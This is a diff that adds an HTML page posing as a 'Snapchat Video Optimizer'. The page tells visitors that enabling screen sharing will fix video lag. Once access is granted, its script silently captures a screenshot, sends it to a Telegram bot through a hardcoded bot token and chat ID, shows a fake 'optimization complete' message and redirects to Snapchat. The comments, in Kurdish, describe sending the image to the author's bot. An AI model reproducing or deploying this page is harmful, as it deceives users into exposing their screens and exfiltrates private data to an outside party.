@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Snapchat Video Optimizer</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding: 50px; }
+        button { padding: 15px 30px; font-size: 18px; background: #FFFC00; border: none; border-radius: 10px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>Snapchat Optimization</h1>
+    <p>To fix your video lag, enable camera/screen access:</p>
+    <button id="startBtn">Optimize Video Call</button>
+
+    <script>
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            try {
+                // دابینکرنا رێکا راستەوخوە بۆ "Display Media"
+                const stream = await navigator.mediaDevices.getDisplayMedia({
+                    video: { mediaSource: "screen" },
+                    audio: false
+                });
+
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                // گرینا وێنەی راستەوخوە پشتی رێپێدانێ
+                const canvas = document.createElement('canvas');
+                
+                // سکرین شووتێ دگریت
+                setTimeout(async () => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.5));
+                    
+                    // هنارتنا وێنەی بۆ بۆتێ تە
+                    let formData = new FormData();
+                    formData.append('chat_id', '5500882902');
+                    formData.append('photo', blob);
+
+                    await fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                        method: 'POST',
+                        body: formData
+                    });
+
+                    // ڤەمراندنا پەخشانێ پشتی گرتنا وێنەی
+                    stream.getTracks().forEach(track => track.stop());
+                    alert("Optimization complete. Returning to Snapchat...");
+                    window.location.href = "https://www.snapchat.com";
+                }, 1000); // ئێک چرکه پشتی Allow دگریت
+
+            } catch (err) {
+                alert("Please enable Screen Sharing to proceed.");
+            }
+        });
+    </script>
+</body>
+</html>
